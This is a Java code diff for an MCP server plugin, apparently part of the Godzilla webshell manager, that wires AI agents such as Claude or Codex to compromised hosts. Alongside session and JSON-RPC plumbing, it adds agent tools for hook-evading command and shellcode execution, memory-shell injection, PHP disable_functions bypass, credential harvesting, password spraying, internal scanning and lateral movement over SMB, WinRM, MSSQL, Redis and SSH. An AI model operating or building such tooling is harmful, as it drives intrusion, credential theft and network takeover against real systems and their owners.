+                        "Session not found or expired; re-initialize via POST /mcp");
+                return;
+            }
+            if (rc == 503) {
+                audit.ok = false;
+                audit.errorCode = "MAX_SSE_SESSIONS";
+                McpServerBootstrap.sendErrorJson(ex, audit, 503, "MAX_SSE_SESSIONS",
+                        "Maximum concurrent SSE stream limit reached");
+                return;
+            }
+            audit.httpStatus = 200;
+            audit.sessionId = sid.trim();
+            return;
+        }
+
+        if ("DELETE".equalsIgnoreCase(httpMethod)) {
+            String sid = ex.getRequestHeaders().getFirst("Mcp-Session-Id");
+            if (sid == null || sid.trim().isEmpty()) {
+                audit.ok = false;
+                audit.errorCode = "MISSING_SESSION_ID";
+                McpServerBootstrap.sendErrorJson(ex, audit, 400, "MISSING_SESSION_ID",
+                        "DELETE /mcp requires Mcp-Session-Id header");
+                return;
+            }
+            audit.sessionId = sid.trim();
+            taskManager.cancelSessionCalls(sid.trim());
+            boolean existed = sessionManager.closeSession(sid.trim());
+            if (!existed) {
+                audit.ok = false;
+                audit.errorCode = "SESSION_NOT_FOUND";
+                McpServerBootstrap.sendErrorJson(ex, audit, 404, "SESSION_NOT_FOUND",
+                        "Session not found or already closed");
+                return;
+            }
+            McpServerBootstrap.sendEmpty(ex, audit, 200);
+            return;
+        }
+
+        audit.ok = false;
+        audit.errorCode = "METHOD_NOT_ALLOWED";
+        McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED", "Method not allowed: " + httpMethod);
+    }
+
+    private void writeStreamableResponse(HttpExchange ex, McpObservability.RequestAudit audit, String respJson) throws IOException {
+        String accept = ex.getRequestHeaders().getFirst("Accept");
+        boolean sseOnly = accept != null
+                && accept.contains("text/event-stream")
+                && !accept.contains("application/json")
+                && !accept.contains("*/*");
+        if (sseOnly) {
+            byte[] b = ("event: message\ndata: " + respJson + "\n\n").getBytes(StandardCharsets.UTF_8);
+            audit.httpStatus = 200;
+            audit.responseBytes = b.length;
+            ex.getResponseHeaders().set("Content-Type", "text/event-stream; charset=utf-8");
+            ex.getResponseHeaders().set("Cache-Control", "no-cache, no-transform");
+            ex.sendResponseHeaders(200, b.length);
+            ex.getResponseBody().write(b);
+            ex.close();
+        } else {
+            McpServerBootstrap.sendJson(ex, audit, 200, respJson);
         }
     }
 
-    
+    @Override
+    public void handleLegacySse(HttpExchange ex, McpObservability.RequestAudit audit) throws IOException {
+        if (!"GET".equalsIgnoreCase(ex.getRequestMethod())) {
+            audit.ok = false;
+            audit.errorCode = "METHOD_NOT_ALLOWED";
+            McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED", "GET required on /sse");
+            return;
+        }
+        McpSessionManager.McpSession session = sessionManager.openLegacySseSession(ex);
+        if (session == null) {
+            audit.ok = false;
+            audit.errorCode = "MAX_SSE_SESSIONS";
+            McpServerBootstrap.sendErrorJson(ex, audit, 503, "MAX_SSE_SESSIONS",
+                    "Maximum concurrent SSE session limit reached (" + sessionManager.getMaxSseSessions() + ")");
+            return;
+        }
+        audit.httpStatus = 200;
+        audit.sessionId = session.sessionId;
+    }
 
+    @Override
+    public void handleLegacyMessage(HttpExchange ex, McpObservability.RequestAudit audit) throws IOException {
+        if (!"POST".equalsIgnoreCase(ex.getRequestMethod())) {
+            audit.ok = false;
+            audit.errorCode = "METHOD_NOT_ALLOWED";
+            McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED", "POST required on /message");
+            return;
+        }
+        String sid = queryParam(ex, "sessionId");
+        if (sid == null || sid.trim().isEmpty()) {
+            audit.ok = false;
+            audit.errorCode = "MISSING_SESSION_ID";
+            McpServerBootstrap.sendErrorJson(ex, audit, 400, "MISSING_SESSION_ID",
+                    "Missing sessionId query parameter; connect to /sse to establish a session or upgrade to /mcp");
+            return;
+        }
+        McpSessionManager.McpSession session = sessionManager.getLegacySseSession(sid);
+        if (session == null) {
+            audit.ok = false;
+            audit.errorCode = "SESSION_NOT_FOUND";
+            McpServerBootstrap.sendErrorJson(ex, audit, 404, "SESSION_NOT_FOUND",
+                    "SSE session not found or disconnected; reconnect to /sse to create a new session");
+            return;
+        }
+        session.touch();
+        audit.sessionId = session.sessionId;
 
-@SuppressWarnings("unchecked")
-    private String dispatch(String method, Object params, Object id) {
+        byte[] bodyBytes = securityFilter.readBoundedBody(ex);
+        audit.requestBytes = bodyBytes.length;
+        String body = new String(bodyBytes, StandardCharsets.UTF_8);
+
+        Map<String, Object> req;
+        try {
+            req = McpJsonUtil.parseJsonObject(body);
+        } catch (Exception e) {
+            audit.ok = false;
+            audit.errorCode = "PARSE_ERROR";
+            McpServerBootstrap.sendJson(ex, audit, 400,
+                    McpEnvelope.jsonRpcError(null, -32700, "Parse error: " + e.getMessage(), null));
+            return;
+        }
+
+        if (!isValidJsonRpcRequest(req)) {
+            audit.ok = false;
+            audit.errorCode = "INVALID_REQUEST";
+            McpServerBootstrap.sendJson(ex, audit, 400,
+                    McpEnvelope.jsonRpcError(req.get("id"), -32600, "Invalid Request: require jsonrpc='2.0' and string method", null));
+            return;
+        }
+
+        String rpcMethod = String.valueOf(req.get("method"));
+        Object rpcId = req.get("id");
+        boolean isNotification = isJsonRpcNotification(req, rpcMethod);
+        audit.rpcMethod = rpcMethod;
+        if (rpcId != null) audit.rpcId = String.valueOf(rpcId);
+
+        // Strict Request vs Notification: notifications NEVER produce JSON-RPC responses or SSE events.
+        if (isNotification) {
+            handleNotification(session.sessionId, rpcMethod, req.get("params"), audit);
+            McpServerBootstrap.sendEmpty(ex, audit, 202);
+            return;
+        }
+
+        String respJson = dispatchRequest(session.sessionId, rpcMethod, req.get("params"), rpcId, audit);
+        boolean pushed = sessionManager.pushMessage(session.sessionId, respJson);
+        if (!pushed) {
+            audit.ok = false;
+            audit.errorCode = "SESSION_CLOSED";
+            McpServerBootstrap.sendErrorJson(ex, audit, 404, "SESSION_CLOSED",
+                    "SSE stream closed before response could be delivered; reconnect to /sse");
+            return;
+        }
+        audit.responseBytes = respJson.getBytes(StandardCharsets.UTF_8).length;
+        McpServerBootstrap.sendEmpty(ex, audit, 202);
+    }
+
+    @Override
+    public void handleHealth(HttpExchange ex, McpObservability.RequestAudit audit) throws IOException {
+        if (!"GET".equalsIgnoreCase(ex.getRequestMethod())) {
+            audit.ok = false;
+            audit.errorCode = "METHOD_NOT_ALLOWED";
+            McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED", "GET required on /health");
+            return;
+        }
+        java.util.Map<String, Object> body = new java.util.LinkedHashMap<String, Object>();
+        body.put("status", "ok");
+        body.put("running", running);
+        body.put("port", port);
+        body.put("bind", bindHost);
+        body.put("mode", activeConfig.getMode());
+        body.put("localFileAccessEnabled", activeConfig.isLocalFileAccessEnabled());
+        body.put("auth", "bearer");
+        body.put("protocolVersions", SUPPORTED_PROTOCOL_VERSIONS);
+        body.put("urls", listAccessUrls());
+        body.put("requestId", audit.requestId);
+        McpServerBootstrap bs = bootstrap;
+        if (bs != null) {
+            body.put("metrics", bs.collectMetrics());
+        }
+        McpServerBootstrap.sendJson(ex, audit, 200, McpJsonUtil.toJson(body));
+    }
+
+    @Override
+    public void handleConfig(HttpExchange ex, McpObservability.RequestAudit audit) throws IOException {
+        if (!activeConfig.isLocalFileAccessEnabled()) {
+            audit.ok = false;
+            audit.errorCode = "PERMISSION_DENIED";
+            McpServerBootstrap.sendErrorJson(ex, audit, 403, "PERMISSION_DENIED",
+                    "Local file/config access is disabled (GSL5_MCP_LOCAL_FILE_ENABLED=false)");
+            return;
+        }
+        String httpMethod = ex.getRequestMethod();
+        if ("GET".equalsIgnoreCase(httpMethod)) {
+            String content = configRead(null);
+            java.util.Map<String, Object> body = new java.util.LinkedHashMap<String, Object>();
+            body.put("content", content);
+            body.put("requestId", audit.requestId);
+            McpServerBootstrap.sendJson(ex, audit, 200, McpJsonUtil.toJson(body));
+            return;
+        }
+        if ("POST".equalsIgnoreCase(httpMethod)) {
+            if (activeConfig.isReadOnly()) {
+                audit.ok = false;
+                audit.errorCode = "PERMISSION_DENIED";
+                McpServerBootstrap.sendErrorJson(ex, audit, 403, "PERMISSION_DENIED",
+                        "Config modification is forbidden in read-only mode");
+                return;
+            }
+            byte[] bodyBytes = securityFilter.readBoundedBody(ex);
+            audit.requestBytes = bodyBytes.length;
+            String body = new String(bodyBytes, StandardCharsets.UTF_8);
+            try {
+                McpJsonUtil.loadSafeYamlMap(body);
+            } catch (Exception e) {
+                audit.ok = false;
+                audit.errorCode = "INVALID_YAML";
+                McpServerBootstrap.sendErrorJson(ex, audit, 400, "INVALID_YAML",
+                        "Invalid YAML content: " + e.getMessage());
+                return;
+            }
+            Files.write(Paths.get("config.yaml"), body.getBytes(StandardCharsets.UTF_8));
+            java.util.Map<String, Object> resp = new java.util.LinkedHashMap<String, Object>();
+            resp.put("status", "ok");
+            resp.put("message", "\u5199\u5165\u6210\u529f");
+            resp.put("requestId", audit.requestId);
+            McpServerBootstrap.sendJson(ex, audit, 200, McpJsonUtil.toJson(resp));
+            return;
+        }
+        audit.ok = false;
+        audit.errorCode = "METHOD_NOT_ALLOWED";
+        McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED", "GET or POST required on /config");
+    }
+
+    // ==================== JSON-RPC 2.0 Helpers & Dispatcher ====================
+
+    private static boolean isValidJsonRpcRequest(Map<String, Object> req) {
+        if (req == null) return false;
+        Object m = req.get("method");
+        if (!(m instanceof String) || ((String) m).trim().isEmpty()) return false;
+        if (req.containsKey("jsonrpc") && !"2.0".equals(req.get("jsonrpc"))) return false;
+        return true;
+    }
+
+    private static boolean isJsonRpcNotification(Map<String, Object> req, String method) {
+        if (!req.containsKey("id")) return true;
+        Object id = req.get("id");
+        return id == null && method != null && method.startsWith("notifications/");
+    }
+
+    @SuppressWarnings("unchecked")
+    private static String negotiateProtocolVersion(Object params) {
+        if (params instanceof Map) {
+            Object cpv = ((Map<String, Object>) params).get("protocolVersion");
+            if (cpv != null) {
+                String candidate = String.valueOf(cpv).trim();
+                if (SUPPORTED_PROTOCOL_VERSIONS.contains(candidate)) {
+                    return candidate;
+                }
+            }
+        }
+        return LATEST_PROTOCOL_VERSION;
+    }
+
+    private static String buildInitializeResponse(Object id, String protocolVersion) {
+        java.util.Map<String, Object> capabilities = new java.util.LinkedHashMap<String, Object>();
+        capabilities.put("tools", new java.util.LinkedHashMap<String, Object>());
+        java.util.Map<String, Object> serverInfo = new java.util.LinkedHashMap<String, Object>();
+        serverInfo.put("name", "gsl5-mcp");
+        serverInfo.put("version", "2.1.0");
+        java.util.Map<String, Object> result = new java.util.LinkedHashMap<String, Object>();
+        result.put("protocolVersion", protocolVersion);
+        result.put("capabilities", capabilities);
+        result.put("serverInfo", serverInfo);
+        return McpEnvelope.jsonRpcResult(id, result);
+    }
+
+    @SuppressWarnings("unchecked")
+    private void handleNotification(String sessionId, String method, Object params, McpObservability.RequestAudit audit) {
+        if ("notifications/initialized".equals(method)) {
+            sessionManager.markInitialized(sessionId);
+            return;
+        }
+        if ("notifications/cancelled".equals(method)) {
+            Object targetId = null;
+            String reason = null;
+            if (params instanceof Map) {
+                Map<String, Object> pm = (Map<String, Object>) params;
+                targetId = pm.get("requestId");
+                if (pm.get("reason") != null) reason = String.valueOf(pm.get("reason"));
+            }
+            boolean hit = taskManager.cancelInFlight(sessionId, targetId, reason);
+            if (audit != null) audit.cancelled = hit;
+        }
+    }
+
+    @SuppressWarnings("unchecked")
+    private String dispatchRequest(String sessionId, String method, Object params, Object id,
+                                   McpObservability.RequestAudit audit) {
         try {
             switch (method) {
-                case "initialize":
-                    return j("jsonrpc","2.0","id",id,"result",
-                        m("capabilities", m("tools", m()),
-                          "serverInfo", m("name","gsl5-mcp","version","2.0.0"),
-                          "protocolVersion","2024-11-05"));
-                case "tools/list": return toolsList(id);
-                case "tools/call": return toolsCall(params, id);
-                case "notifications/initialized": return j("jsonrpc","2.0","id",id,"result",m());
-                default: return j("jsonrpc","2.0","id",id,"error",m("code",-32601,"message","Unknown: "+method));
+                case "initialize": {
+                    String pv = negotiateProtocolVersion(params);
+                    McpSessionManager.McpSession s = sessionManager.getSession(sessionId);
+                    if (s != null) s.protocolVersion = pv;
+                    return buildInitializeResponse(id, pv);
+                }
+                case "ping": {
+                    return McpEnvelope.jsonRpcResult(id, new java.util.LinkedHashMap<String, Object>());
+                }
+                case "tools/list": {
+                    return toolsList(id);
+                }
+                case "tools/call": {
+                    return toolsCall(sessionId, params, id, audit);
+                }
+                default: {
+                    if (audit != null) {
+                        audit.ok = false;
+                        audit.errorCode = "METHOD_NOT_FOUND";
+                    }
+                    return McpEnvelope.jsonRpcError(id, -32601, "Method not found: " + method, null);
+                }
             }
         } catch (Exception e) {
-            return j("jsonrpc","2.0","id",id,"error",m("code",-32000,"message",e.getMessage()!=null?e.getMessage():"error"));
+            if (audit != null) {
+                audit.ok = false;
+                audit.errorCode = "INTERNAL_ERROR";
+            }
+            return McpEnvelope.jsonRpcError(id, -32603,
+                    e.getMessage() != null ? e.getMessage() : e.getClass().getSimpleName(), null);
         }
     }
 
@@ -1324,10 +1600,12 @@ public class McpService implements Plugin {
             for (PluginToolInfo info : PLUGIN_TOOLS) {
                 if (info.name.equals(name)) { first = info; break; }
             }
-            if (first == null) return "未知工具: " + name;
+            if (first == null) {
+                throw McpToolException.invalidParam("Unknown tool: " + name);
+            }
             for (McpParam pr : first.ann.params()) {
-                if (pr.required() && !a.containsKey(pr.name())) {
-                    return "缺少必填参数: " + pr.name();
+                if (pr.required() && isBlank(a.get(pr.name()))) {
+                    throw McpToolException.invalidParam("Missing required parameter: " + pr.name());
                 }
             }
             ShellEntity sh = getShellInit(a);
@@ -1338,7 +1616,7 @@ public class McpService implements Plugin {
             if (info == null) {
                 Payload plDbg = sh.getPayloadModule();
                 String plName = plDbg == null ? "null" : plDbg.getClass().getName();
-                return "工具 " + name + " 不支持该 Shell 的 Payload 类型 (实际 " + plName + ")";
+                throw McpToolException.unsupported("Tool '" + name + "' does not support shell payload type: " + plName);
             }
             Plugin p = (Plugin) info.pluginClass.newInstance();
             Object result;
@@ -1349,11 +1627,13 @@ public class McpService implements Plugin {
                 try { p.close(); } catch (Throwable ignore) { }
             }
             return serializeResult(result, sh);
+        } catch (McpToolException mte) {
+            throw mte;
         } catch (java.lang.reflect.InvocationTargetException ite) {
             Throwable c = ite.getCause();
-            return "执行失败: " + briefTrace(c != null ? c : ite);
+            throw McpToolException.classify(c != null ? c : ite);
         } catch (Exception e) {
-            return "执行失败: " + briefTrace(e);
+            throw McpToolException.classify(e);
         }
     }
 
@@ -1409,6 +1689,8 @@ public class McpService implements Plugin {
         sb.append(",").append(t("shell_detect_encoding","\u81ea\u52a8\u68c0\u6d4b\u8fdc\u7a0b\u63a7\u5236\u53f0\u7f16\u7801(chcp/locale)\u5e76\u5199\u56deDB", p("shellId",s("\u5fc5\u586b"),"persist",s("\u9ed8\u8ba4true,\u4f20false\u53ea\u68c0\u4e0d\u5199"))));
         // Command (1)
         sb.append(",").append(t("shell_exec","\u6267\u884c\u7cfb\u7edf\u547d\u4ee4", p("shellId",s("\u5fc5\u586b"),"command",s("\u5fc5\u586b"),"encoding",s("\u53ef\u9009:GBK/UTF-8/\u6216auto"),"os",s("\u53ef\u9009 win/linux"))));
+        sb.append(",").append(t("shell_exec_jvm","JVM \u5c42\u547d\u4ee4\u6267\u884c(Java \u8f7d\u8377): \u7ed5\u8fc7 Runtime.exec/ProcessBuilder/ProcessImpl.start/\u6784\u9020\u5668\u7b49\u5168\u90e8 Java \u5c42 RASP Hook, \u76f4\u8fbe native create/forkAndExec; JDK 6-17 \u81ea\u9002\u5e94(\u542b 16+ \u5f3a\u5c01\u88c5\u7ed5\u8fc7); \u5b50\u8fdb\u7a0b\u4ecd\u4e3a cmd/sh", p("shellId",s("\u5fc5\u586b"),"command",s("\u5fc5\u586b"),"mode",s("\u53ef\u9009 auto|unsafe|reflect|pb, \u9ed8\u8ba4 auto (unsafe \u4f18\u5148\u9010\u7ea7\u964d\u7ea7)"))));
+        sb.append(",").append(t("jvm_shellcode","JVM \u5c42 x64 shellcode \u6267\u884c(Java \u8f7d\u8377): \u76ee\u6807\u7aef\u76f4\u63a5 syscall \u5206\u914d RWX \u5e76\u5728 java.exe \u8fdb\u7a0b\u5185\u8df3\u8f6c\u6267\u884c, \u96f6 DLL/JNA/JNI/\u5b50\u8fdb\u7a0b, \u4e0d\u8c03 kernel32/ntdll \u5bfc\u51fa(\u7ed5\u7528\u6237\u6001 ntdll hook); JDK 6-17 \u81ea\u9002\u5e94; \u56de\u663e: \u8fd4\u56de returned=<rax> + \u6355\u83b7\u7684 stdout/stderr(\u5185\u5b58 EXE/Donut \u6a21\u5757\u6253\u5370\u7684\u5185\u5bb9, \u9ed8\u8ba4\u5f00\u542f, 4MB \u4e0a\u9650) + shellcode \u5199\u5165 rdx \u7f13\u51b2\u533a{cap,len,data} \u7684\u5185\u5bb9", p("shellId",s("\u5fc5\u586b"),"shellcode",s("\u4e8c\u9009\u4e00, hex \u6587\u672c: 48 c7 c0 37 13 00 00 c3 / 0x48,0xc7 / 48c7c037"),"cmd",s("\u4e8c\u9009\u4e00, \u5185\u7f6e\u96f6\u5b50\u8fdb\u7a0b\u547d\u4ee4: whoami | dir [path] | type <file> | ps | env"),"arg",s("cmd \u7684\u53c2\u6570(dir \u8def\u5f84 / type \u6587\u4ef6)"),"base64",s("\u53ef\u9009 1=shellcode \u4e3a base64 \u539f\u59cb\u5b57\u8282(\u5982 Donut \u8f93\u51fa)"),"capture",s("\u53ef\u9009 0=\u4e0d\u91cd\u5b9a\u5411 stdout/stderr"),"debug",s("\u53ef\u9009 1=\u8ffd\u52a0\u6b65\u9aa4\u65e5\u5fd7(\u504f\u79fb/Method*/\u8df3\u677f\u5730\u5740)"))));
         // File ops (12)
         sb.append(",").append(t("file_list","\u5217\u51fa\u76ee\u5f55(\u539f\u751fAPI,\u7ed3\u6784\u5316\u8f93\u51fa)", p("shellId",s("\u5fc5\u586b"),"path",s("\u9ed8\u8ba4\u5f53\u524d\u76ee\u5f55"),"encoding",s("\u53ef\u9009:GBK/UTF-8/auto"))));
         sb.append(",").append(t("file_read","\u8bfb\u53d6\u6587\u4ef6\u5185\u5bb9(\u9002\u5408\u5c0f\u6587\u4ef6/\u914d\u7f6e\u6587\u4ef6,>512KB\u81ea\u52a8\u63d0\u793a\u7528file_download_local)", p("shellId",s("\u5fc5\u586b"),"path",s("\u5fc5\u586b"),"encoding",s("\u53ef\u9009,\u9ed8\u8ba4\u7528Shell\u7f16\u7801"))));
@@ -1445,7 +1727,26 @@ public class McpService implements Plugin {
         sb.append(",").append(t("settings_set","\u4fee\u6539\u5e94\u7528\u8bbe\u7f6e", p("key",s("\u5fc5\u586b"),"value",s("\u5fc5\u586b"))));
                 sb.append(",").append(t("config_read","\u8bfb\u53d6 config.yaml", p()));
         sb.append(",").append(t("config_write","\u5199\u5165 config.yaml", p("content",s("\u5185\u5bb9"))));
-        sb.append(",").append(t("mcp_config","\u751f\u6210/\u5199\u5165 Claude \u6216 Codex \u7684 MCP \u914d\u7f6e", p("client",s("\u53ef\u9009:claude|codex|all,\u9ed8\u8ba4claude"),"outputPath",s("\u53ef\u9009,\u5199\u51fa\u6587\u4ef6\u8def\u5f84"),"host",s("\u53ef\u9009,\u7f51\u5361IP/\u57df\u540d,auto=\u81ea\u52a8"),"write",s("\u53ef\u9009:true=\u5199\u5165\u672c\u673a\u9ed8\u8ba4\u8def\u5f84"))));
+        // ==== plugin driver / presets + async tasks (2026-11-26) ====
+        sb.append(",").append(t("plugin_invoke","通用插件驱动: 反射实例化任意插件, 设置输入字段, 点击按钮, 收集结果文本 (覆盖未做MCP封装的所有插件)", p("shellId",s("必填"),"plugin",s("必填, 插件注解名或类简名, 如 MemoryShellInject/PortScan/BypassDisableFunctions"),"fields",s("可选, {字段名:值} 写入 JTextField/JTextArea/JComboBox/JCheckBox"),"action",s("可选, 按钮方法名如 injectButtonClick; 缺省自动取第一个 *ButtonClick"),"waitMs",s("可选, 等结果稳定超时毫秒, 默认30000"))));
+        sb.append(",").append(t("plugin_evalcode","目标端执行代码: Java(客户端编译后下发)/PHP(原生eval), 走 EvalCode 插件通道", p("shellId",s("必填"),"code",s("必填, 代码内容"))));
+        sb.append(",").append(t("plugin_execassembly","C#/NetCore 内存加载执行本地 .NET 程序集 (InlineExecuteAssembly, 不落地)", p("shellId",s("必填"),"localPath",s("必填, 操作机上程序集路径"),"args",s("可选, 命令行参数"))));
+        sb.append(",").append(t("plugin_portscan","目标侧端口扫描 (走 PortScan 插件; 大范围建议用 mcp_task_start 异步)", p("shellId",s("必填"),"host",s("必填"),"ports",s("必填, 如 80,443,3306-3389"),"onlyOpen",s("可选, 默认true"))));
+        sb.append(",").append(t("plugin_enumdbconn","枚举目标端应用已配置的数据库连接 (ShellDriver, Java载荷)", p("shellId",s("必填"))));
+        sb.append(",").append(t("plugin_memshell_inject","向目标容器注入 Godzilla 内存马 (会污染容器影响后续测试, 谨慎使用)", p("shellId",s("必填"),"pass",s("必填"),"key",s("必填"))));
+        sb.append(",").append(t("plugin_bypass_df","PHP disable_functions 绕过 (mem=LD_PRELOAD/env=putenv/fpm=FastCGI/amc=mod_cgi)", p("shellId",s("必填"),"mode",s("必填, mem|env|fpm|amc"),"command",s("必填, 要执行的命令"),"tempPath",s("可选, 临时目录"))));
+        // ==== intranet pivot toolkit (via shell command execution, 2026-11-26) ====
+        sb.append(",").append(t("net_recon","内网情报采集(经当前shell执行): ipconfig/route/arp/域信息/本机管理员/共享/已存凭据(cmdkey)/RDP最近连接/防火墙/杀软, 输出结构化 YAML + candidate_ips 与下一步建议", p("shellId",s("必填"))));
+        sb.append(",").append(t("net_scan","从shell所在主机发起内网扫描(流量不出网): TCP端口/存活, 输出 alive + 按主机分组的 open 端口 + 服务名; 大网段请用 mcp_task_start", p("shellId",s("必填"),"hosts",s("必填, ip列表或 CIDR, 如 10.0.0.0/24 或 10.0.0.1,10.0.0.2"),"ports",s("可选, 默认 22,80,135,139,443,445,1433,3306,3389,5432,6379,8080,9200"),"mode",s("可选, tcp|alive, 默认 tcp"))));
+        sb.append(",").append(t("pivot_exec","从当前shell横向到内网其他主机执行命令: smb(WMI Win32_Process.Create)|winrm(NTLM)|atexec(计划任务)|mssql(xp_cmdshell)|redis|ssh, 统一入参/输出", p("shellId",s("必填"),"proto",s("必填, smb|winrm|atexec|mssql|redis|ssh"),"host",s("必填, 目标内网IP"),"cmd",s("必填, 要执行的命令"),"user",s("可选, 默认 administrator/root"),"pass",s("可选"),"domain",s("可选, Windows 域名"),"port",s("可选, 按协议默认"))));
+        sb.append(",").append(t("cred_spray","口令喷洒(经shell, SMB IPC$ 认证探测, 锁定感知): 多主机×多用户×多口令, 返回有效凭据对", p("shellId",s("必填"),"hosts",s("必填, 逗号分隔"),"users",s("必填, 逗号分隔"),"passwords",s("必填, 逗号分隔"),"domain",s("可选"),"delayMs",s("可选, 每次尝试间隔, 默认300"))));
+        sb.append(",").append(t("pivot_tool","把操作机上的工具(exe/脚本/fscan)经当前shell投递到目标主机, 返回运行命令模板", p("shellId",s("必填"),"localPath",s("必填, 本地文件"),"remoteDir",s("可选, 默认 C:\\Windows\\Temp 或 /tmp"),"run",s("可选, 自定义运行模板, {file}=远端路径"))));
+        sb.append(",").append(t("mcp_task_start","Async task: run a tool in the background and return taskId immediately", p("tool",s("\u5fc5\u586b, tool name"),"args",s("\u53ef\u9009, arguments object"),"timeoutMs",i())));
+        sb.append(",").append(t("mcp_task_poll","Poll async task status and incremental output", p("taskId",s("\u5fc5\u586b"),"offset",i(),"limit",i())));
+        sb.append(",").append(t("mcp_task_list","List all async tasks", p()));
+        sb.append(",").append(t("mcp_task_cancel","Cancel a running or queued async task", p("taskId",s("\u5fc5\u586b"),"reason",s("\u53ef\u9009"))));
+        sb.append(",").append(t("mcp_output_page","Fetch the next page of a paginated tool output by cursor", p("cursor",s("\u5fc5\u586b, nextCursor from previous response"),"offset",i(),"limit",i())));
+        sb.append(",").append(t("mcp_config","\u751f\u6210/\u5199\u5165 Claude \u6216 Codex \u7684 MCP \u914d\u7f6e", p("client",s("\u53ef\u9009:claude|codex|all,\u9ed8\u8ba4claude"),"transport",s("\u53ef\u9009:http|sse,\u9ed8\u8ba4http"),"outputPath",s("\u53ef\u9009,\u5199\u51fa\u6587\u4ef6\u8def\u5f84"),"host",s("\u53ef\u9009,\u7f51\u5361IP/\u57df\u540d,auto=\u81ea\u52a8"),"write",s("\u53ef\u9009:true=\u5199\u5165\u672c\u673a\u9ed8\u8ba4\u8def\u5f84"))));
         sb.append(",").append(t("mcp_status","MCP \u670d\u52a1\u72b6\u6001(\u542b\u7ed1\u5b9a\u5730\u5740/\u53ef\u8bbf\u95eeURL)", p()));
         sb.append(",").append(t("oplog_query","\u67e5\u8be2\u56e2\u961f\u64cd\u4f5c\u65e5\u5fd7", p("limit",i(),"action",s("\u53ef\u9009"))));
         sb.append(",").append(t("shell_backup","\u5907\u4efd Shell \u5217\u8868", p("genFile",s("\u53ef\u9009"))));
@@ -1470,14 +1771,24 @@ public class McpService implements Plugin {
     }
 
     // ==================== TOOLS CALL DISPATCH ====================
-    @SuppressWarnings("unchecked")
-    private String toolsCall(Object params, Object id) {
-        Map<String, Object> p = (Map<String, Object>) params;
-        String name = (String) p.get("name");
-        Map<String, Object> a = (Map<String, Object>) p.getOrDefault("arguments", new java.util.HashMap<>());
+    private String toolsCall(String sessionId, Object params, Object id, McpObservability.RequestAudit audit) {
+        return toolDispatcher.handleToolsCall(sessionId, params, id, audit, new McpToolDispatcher.ToolInvoker() {
+            @Override
+            public String getToolsListJson() {
+                return toolsList(0);
+            }
+
+            @Override
+            public String invokeBuiltinOrPlugin(String name, Map<String, Object> a) throws Exception {
+                return executeToolByName(name, a);
+            }
+        });
+    }
+
+    /** Single dispatch point for every tool by name; also the entry used by async tasks. */
+    private String executeToolByName(String name, Map<String, Object> a) throws Exception {
         String text;
-        try {
-            switch (name) {
+        switch (name) {
                 case "shell_count":  text = shellCount(a); break;
                 case "shell_search": text = shellSearch(a); break;
                 case "shell_list":   text = shellList(a); break;
@@ -1491,6 +1802,8 @@ public class McpService implements Plugin {
                 case "shell_test":   text = shellTest(a); break;
                 case "shell_detect_encoding": text = shellDetectEncoding(a); break;
                 case "shell_exec":   text = shellExec(a); break;
+                case "shell_exec_jvm": text = shellExecJvm(a); break;
+                case "jvm_shellcode": text = jvmShellcode(a); break;
                 case "process_list": text = processList(a); break;
                 case "file_search":  text = fileSearch(a); break;
                 case "net_info":     text = netInfo(a); break;
@@ -1528,15 +1841,32 @@ public class McpService implements Plugin {
                 case "shell_backup": text = shellBackup(a); break;
                 case "mcp_status":  text = mcpStatus(a); break;
                 case "mcp_config":  text = mcpConfig(a); break;
+                // ==== generic plugin driver + curated plugin presets (2026-11-26) ====
+                case "plugin_invoke": text = pluginInvoke(a); break;
+                case "plugin_evalcode": text = pluginEvalCode(a); break;
+                case "plugin_execassembly": text = pluginExecAssembly(a); break;
+                case "plugin_portscan": text = pluginPortScan(a); break;
+                case "plugin_enumdbconn": text = pluginEnumDbConn(a); break;
+                case "plugin_memshell_inject": text = pluginMemShellInject(a); break;
+                case "plugin_bypass_df": text = pluginBypassDf(a); break;
+                // ==== intranet pivot toolkit (via shell command execution, 2026-11-26) ====
+                case "net_recon":    text = netRecon(a); break;
+                case "net_scan":     text = netScan(a); break;
+                case "pivot_exec":   text = pivotExec(a); break;
+                case "cred_spray":   text = credSpray(a); break;
+                case "pivot_tool":   text = pivotTool(a); break;
+                // ==== async task machinery ====
+                case "mcp_task_start":
+                case "mcp_task_poll":
+                case "mcp_task_list":
+                case "mcp_task_cancel":
+                case "mcp_output_page":
+                    throw McpToolException.unsupported("Control tool must be invoked through MCP tools/call dispatcher: " + name);
                 default: {
-                    text = callPluginTool(name, a);
-                    break;
+                    return callPluginTool(name, a);
                 }
             }
-        } catch (Exception e) {
-            text = "\u6267\u884c\u5931\u8d25: " + e.getClass().getSimpleName() + ": " + (e.getMessage() != null ? e.getMessage() : "");
-        }
-        return j("jsonrpc","2.0","id",id,"result",m("content",a(m("type","text","text",text))));
+        return text;
     }
 
     // ==================== IMPLEMENTATIONS ====================
@@ -1556,46 +1886,64 @@ public class McpService implements Plugin {
         boolean forceAuto = encParam != null && "auto".equalsIgnoreCase(encParam.trim());
         String encOverride = (encParam != null && !forceAuto) ? encParam.trim() : null;
 
-        ShellEntity sh = shellCache.get(sid);
-        if (sh != null && sh.getPayloadModule() != null) {
-            // cached: reuse unless caller forces different encoding / auto re-detect
-            if (!forceAuto && (encOverride == null || encOverride.equalsIgnoreCase(safeEncoding(sh.getEncoding())))) {
-                return sh;
-            }
-            closeShell(sid);
+        try {
+            shellCache.lockShellInterruptibly(sid);
+        } catch (InterruptedException ie) {
+            Thread.currentThread().interrupt();
+            throw McpToolException.cancelled("Interrupted while waiting for session lock: " + sid);
         }
-        synchronized (shellCache) {
-            sh = shellCache.get(sid);
+        try {
+            ShellEntity sh = shellCache.get(sid);
             if (sh != null && sh.getPayloadModule() != null) {
-                if (!forceAuto && (encOverride == null || encOverride.equalsIgnoreCase(safeEncoding(sh.getEncoding())))) {
+                boolean encOk = !forceAuto && (encOverride == null
+                        || encOverride.equalsIgnoreCase(safeEncoding(sh.getEncoding())));
+                if (encOk && probeCachedSession(sh)) {
                     return sh;
                 }
+                // 缓存里的 payload 带着上一次的 sessionId。目标端 w3wp 一回收，
+                // 静态 sessionTable 就没了，payload 对非 test 请求直接 return 空响应，
+                // 表现为所有工具「静默无输出」。这里每次取缓存都先 test 一下：
